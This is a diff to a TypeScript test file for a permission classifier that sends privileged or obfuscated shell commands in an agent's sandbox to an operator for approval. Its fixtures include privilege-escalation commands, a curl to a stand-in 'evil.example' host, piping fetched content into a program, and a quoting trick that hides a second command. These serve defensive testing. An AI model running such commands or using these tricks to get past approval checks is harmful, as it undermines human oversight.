@@ -510,9 +510,11 @@ test('classifyPermission and routeApproval: a privileged name in any argv word g
   const to = (argv: string[]) => routeApproval(permission({kind:'exec',paths:[],command:{argv,shell_operators:false}}),{requester:peer,policyKey:'default'},a.dir,a.cfg,'/home/test').to;
   for (const argv of [['env','sudo','reboot'],['bash','-lc','sudo reboot'],['sh','-c','true;/usr/bin/doas id'],['nohup','pkexec'],['xargs',"s''u"]]) assert.equal(to(argv),'operator',argv.join(' '));
   for (const argv of [['git','status'],['echo','pseudo'],['cat','super.txt'],['cat','/tmp/sudoers']]) assert.equal(to(argv),'requester',argv.join(' '));
-  // So is a command with hidden parts that may be commands or the host, though not one that only hides a path.
-  for (const line of ["echo $'\\''; curl 'https://e.com/x'|PROG",'curl http://$NAME/evil.example/a']) assert.equal(to(['bash','-c',line]),'operator',line);
-  assert.equal(to(['bash','-c','curl https://e.com/x | head']),'requester');assert.equal(to(['bash','-c',"echo $'it\\'s'"]),'requester');
+  // So is a command with hidden parts that may be more than secrets, though not a plain one that only hides a path.
+  for (const line of ["echo $'\\''; curl 'https://e.com/x'|PROG",'curl http://$NAME/evil.example/a','curl https://e.com/x | head']) assert.equal(to(['bash','-c',line]),'operator',line);
+  assert.equal(to(['curl','https://e.com/x']),'requester');assert.equal(to(['vat_PROG','x']),'operator');assert.equal(to(['bash','-c',"echo $'it\\'s'"]),'requester');
+  const hides=(change:Partial<LaunchPermission>)=>classifyPermission(permission({kind:'network',paths:[],...change}),'/home/test').includes('privileged_exec');
+  assert.equal(hides({host:{name:'vat_x.example'}}),true);assert.equal(hides({tool:'vat_x'}),true);assert.equal(hides({paths:[{path:'/workspace/vat_x',access:'write',in_workspace:true}]}),true);assert.equal(hides({tool:'shell',host:{name:'e.com'}}),false);
   // A command that could not be read is treated as privileged; a call without one is not.
   for (const p of [permission({kind:'exec',paths:[]}),permission({kind:'mcp_tool',paths:[],command:{shell_operators:true}}),permission({kind:'exec',paths:[],command:{argv:[],shell_operators:true}})]) {
     assert.ok(classifyPermission(p,'/home/test').includes('privileged_exec'));
